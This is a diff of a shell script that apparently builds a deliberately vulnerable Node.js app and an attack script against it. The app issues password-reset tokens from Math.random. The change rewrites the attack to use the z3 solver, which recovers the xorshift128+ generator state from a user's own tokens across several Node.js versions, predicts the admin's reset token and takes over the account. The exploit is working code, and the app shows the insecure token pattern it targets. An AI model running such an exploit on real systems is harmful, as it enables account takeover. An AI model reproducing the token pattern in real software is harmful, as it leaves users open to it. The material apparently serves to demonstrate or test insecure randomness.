@@ -16,73 +16,72 @@ unsafe() {
   app.get('/reset', (req, res) => res.send(`New password for: ${tokens.get(req.query.token)}`));
   app.listen(process.env.PORT);
 E
-  # Calculates the next number of Math.random from the last ones. Node.js uses the
-  # algorithm xorshift128+, and gives out each group of 64 numbers backwards.
+  # Calculates the next number of Math.random from the last ones. The solver z3 finds the
+  # state of Math.random that fits them.
   write attack.js <<'E'
+  import { init } from 'z3-solver';
+
   const M = (1n << 64n) - 1n;
   const site = `http://127.0.0.1:${process.env.PORT}`;
   const page = async (path) => (await fetch(site + path)).text();
 
-  // Each bit of the state is a mix (XOR) of the 128 bits at the start, so it is a set of bits.
-  const start = () => [0, 64].map((from) => Array.from({ length: 64 }, (_, i) => 1n << BigInt(from + i)));
-  const xor = (a, b) => a.map((x, i) => x ^ b[i]);
-  const left = (a, n) => a.map((_, i) => (i >= n ? a[i - n] : 0n));
-  const right = (a, n) => a.map((_, i) => (i + n < 64 ? a[i + n] : 0n));
-  const step = ([s0, s1]) => {
-    let x = s0;
-    x = xor(x, left(x, 23));
-    x = xor(x, right(x, 17));
-    x = xor(x, s1);
-    x = xor(x, right(s1, 26));
-    return [s1, x];
-  };
+  // Math.random of Node.js uses the algorithm xorshift128+, and gives out each group of 64
+  // numbers backwards. Its versions turn the state into a number in different ways.
+  const ways = [
+    { bits: 52, sum: false }, // Node.js 22 and older
+    { bits: 53, sum: false }, // Node.js 24
+    { bits: 53, sum: true }, // Node.js 26 and newer
+  ];
   const next = ([s0, s1]) => {
     let x = s0;
     x ^= (x << 23n) & M; x ^= x >> 17n; x ^= s1; x ^= s1 >> 26n;
     return [s1, x];
   };
-  // The first bits of the state are the number: 52 bits, or 53 in newer versions of Node.js.
-  let size = 52;
-  const bits = (number) => BigInt(number * 2 ** size);
-  const number = (s0) => Number(s0 >> BigInt(64 - size)) / 2 ** size;
+  const number = (way, [s0, s1]) => {
+    const value = (way.sum ? s0 + s1 : s0) & M;
+    return Number(value >> BigInt(64 - way.bits)) / 2 ** way.bits;
+  };
 
-  // solve finds the state before these numbers, or nothing if they don't fit.
-  function solve(numbers) {
-    const rows = [];
-    let state = start();
+  // solve finds the state before these numbers, or nothing if they don't fit. The solver z3
+  // tries out the 128 bits of the state.
+  const { Context } = await init();
+  const z = Context('main');
+  async function solve(way, numbers) {
+    const start = [z.BitVec.const('s0', 64), z.BitVec.const('s1', 64)];
+    const solver = new z.Solver();
+    let [s0, s1] = start;
     for (const seen of numbers) {
-      state = step(state);
-      for (let i = 0; i < size; i++) {
-        let row = state[0][i + 64 - size] | (((bits(seen) >> BigInt(i)) & 1n) << 128n);
-        for (const [bit, other] of rows) if ((row >> bit) & 1n) row ^= other;
-        if (row === 0n) continue;
-        const coefficients = row & ((1n << 128n) - 1n);
-        if (coefficients === 0n) return;
-        const bit = BigInt(coefficients.toString(2).length - 1);
-        for (const r of rows) if ((r[1] >> bit) & 1n) r[1] ^= row;
-        rows.push([bit, row]);
-      }
+      let x = s0;
+      x = x.xor(x.shl(23)); x = x.xor(x.lshr(17)); x = x.xor(s1); x = x.xor(s1.lshr(26));
+      [s0, s1] = [s1, x];
+      const value = way.sum ? s0.add(s1) : s0;
+      const bits = z.BitVec.val(BigInt(seen * 2 ** way.bits), way.bits);
+      solver.add(value.extract(63, 64 - way.bits).eq(bits));
     }
-    if (rows.length < 128) return;
-    let all = 0n;
-    for (const [bit, row] of rows) all |= ((row >> 128n) & 1n) << bit;
-    return [all & M, all >> 64n];
+    if ((await solver.check()) !== 'sat') return;
+    const model = solver.model();
+    return start.map((bits) => model.eval(bits).value());
   }
 
   const mine = [];
   for (let i = 0; i < 100; i++) mine.push(await page('/forgot-password?user=eve'));
   await page('/forgot-password?user=admin');
 
-  // Five of our numbers from the same group are enough to calculate all that come later.
+  // Six of our numbers from the same group are enough to calculate all that come later.
   const numbers = mine.map(Number);
   if (numbers.some(Number.isNaN)) throw new Error('These tokens do not come from Math.random');
-  if (numbers.some((n) => !Number.isInteger(n * 2 ** size))) size = 53;
-  let state;
-  for (let i = 0; !state && i + 5 <= numbers.length; i++) state = solve(numbers.slice(i, i + 5).reverse());
+  let way, state;
+  const fits = (w) => numbers.every((n) => Number.isInteger(n * 2 ** w.bits));
+  for (way of ways.filter(fits)) {
+    for (let i = 0; !state && i + 6 <= numbers.length; i += 6) {
+      state = await solve(way, numbers.slice(i, i + 6).reverse());
+    }
+    if (state) break;
+  }
   if (!state) throw new Error('Node.js calculates its random numbers in another way now');
   for (let n = 0; n < 300; n++) {
-    const guess = number(state[0]);
     state = next(state);
+    const guess = number(way, state);
     if (numbers.includes(guess)) continue;
     const answer = await page(`/reset?token=${guess}`);
     if (answer.includes('admin')) {
@@ -90,6 +89,7 @@ E
       break;
     }
   }
+  process.exit(0);
 E
 }
 
